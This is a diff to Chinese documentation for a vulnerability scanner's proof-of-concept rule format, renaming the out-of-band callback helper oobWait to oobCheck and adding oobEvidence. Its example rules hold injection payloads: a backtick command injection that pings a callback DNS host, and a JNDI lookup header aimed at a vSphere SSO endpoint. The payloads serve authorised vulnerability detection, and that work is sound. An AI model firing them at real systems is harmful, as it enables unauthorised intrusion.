@@ -34,7 +34,7 @@
 | [bcount](#bcount) | "re".bcount(response.body) |
 | [rmatches](#rmatches) | "re".rmatches(response_text) |
 | [rcount](#rcount) | "re".rcount(response_text) |
-| [OOB](#oob) | oobWait(oob, protocol, timeout) |
+| [OOB](#oob) | oobCheck(protocol, timeout) / oobEvidence() |
 | [Ysoserial](#ysoserial) | ysoserial(payload, command, encode) |
 | [AesCBC](#aescbc) | aesCBC(text, key, iv) |
 | [AesECB](#aesecb) | aesECB(text, key) / aesECBNoPad(text, key) |
@@ -1062,12 +1062,13 @@ PoC 中默认提供 `oob` 变量，无需再在 `set:` 中初始化。
 
 - `{{oob.HTTP}}`：OOB 的 HTTP URL，一般用于 `curl {{oob.HTTP}}`
 - `{{oob.DNS}}`：OOB 的 DNS 域名，一般用于 `ping {{oob.DNS}}`
-- `oobWait(oob, protocol, timeout)`：等待 OOB 命中（`protocol` 可用 `oob.ProtocolHTTP/oob.ProtocolDNS` 或 `"http"/"dns"`）
+- `oobCheck(protocol, timeout)`：等待 OOB 命中（`protocol` 可用 `oob.ProtocolHTTP/oob.ProtocolDNS` 或 `"http"/"dns"`；推荐：dns=5、http=3）
+- `oobEvidence()`：获取 OOB 命中证据摘要（命中后返回 `protocol/count/last_at` + 最近几条命中记录摘要）
 
 推荐实践：
-- 一般将“触发成功”的条件与 `oobWait` 组合在同一个 `expression`：例如 `response.status == 200 && oobWait(oob, oob.ProtocolHTTP, 3)`
+- 一般将“触发成功”的条件与 `oobCheck` 组合在同一个 `expression`：例如 `response.status == 200 && oobCheck("http", 3)`
 - 超时建议：HTTP 通常用 `3`；DNS 通常用 `5`；若回连可能异步触发（队列/定时任务/出网慢），可逐步提高到 `8~15`
-- 第一个参数需要传 `oob`：它承载本次扫描的 OOB 上下文（如 `Filter/HTTP/DNS`），`oobWait` 通过 `oob.Filter` 来等待命中
+- 命中后终端输出与报告里会展示 `oob_evidence`，方便复核与留证
 
 #### OOB HTTP
 
@@ -1093,7 +1094,7 @@ rules:
           </param>
           </params>
         </methodCall>
-    expression: oobWait(oob, oob.ProtocolHTTP, 3)
+    expression: oobCheck(oob.ProtocolHTTP, 3)
 expression: r0()
 ```
 
@@ -1130,7 +1131,7 @@ rules:
     request:
       method: GET
       path: /cmd=`ping {{oob.DNS}}`
-    expression: oobWait(oob, oob.ProtocolDNS, 5)
+    expression: oobCheck(oob.ProtocolDNS, 5)
 expression: r0()
 ```
 
@@ -1158,7 +1159,7 @@ rules:
       path: /websso/SAML2/SSO/vsphere.local?SAMLRequest=
       headers:
         X-Forwarded-For: "${jndi://{{oob.DNS}}}"
-    expression: oobWait(oob, oob.ProtocolDNS, 5)
+    expression: oobCheck(oob.ProtocolDNS, 5)
 expression: r0()
 ```
 
